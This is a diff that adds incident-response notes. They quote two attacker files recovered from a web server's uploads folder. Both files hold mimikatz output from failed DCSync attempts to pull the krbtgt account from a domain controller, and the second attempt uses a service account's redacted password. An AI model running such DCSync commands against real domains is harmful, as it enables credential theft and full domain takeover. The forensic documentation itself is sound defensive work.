@@ -1,0 +1,44 @@
+# web01 attacker recon notes (dc1.txt, dc2.txt) — credential values REDACTED
+# Source: osdisk-web01.vhd (read-only) -> C:\inetpub\mizanpay\uploads\kyc\CUS-777777\
+
+===== dc1.txt  (780 B) =====
+
+  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/
+
+mimikatz(commandline) # lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt
+[DC] 'corp.mizanchain.com' will be the domain
+[DC] 'dc01.corp.mizanchain.com' will be the DC server
+[DC] 'krbtgt' will be the user account
+[rpc] Service  : ldap
+[rpc] AuthnSvc : GSS_NEGOTIATE (9)
+ERROR kuhl_m_lsadump_dcsync ; GetNCChanges: 0x000020f7 (8439)
+
+mimikatz # 
+
+===== dc2.txt  (962 B) =====
+
+  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/
+
+mimikatz(commandline) # lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:<REDACTED>
+[DC] 'corp.mizanchain.com' will be the domain
+[DC] 'dc01.corp.mizanchain.com' will be the DC server
+[DC] 'krbtgt' will be the user account
+[rpc] Service  : ldap
+[rpc] AuthnSvc : GSS_NEGOTIATE (9)
+[rpc] Username : svc_settle
+[rpc] Domain   : MIZAN
+[rpc] Password : <REDACTED>
+ERROR kuhl_m_lsadump_dcsync ; GetNCChanges: 0x000020f7 (8439)
+
+mimikatz # 
+
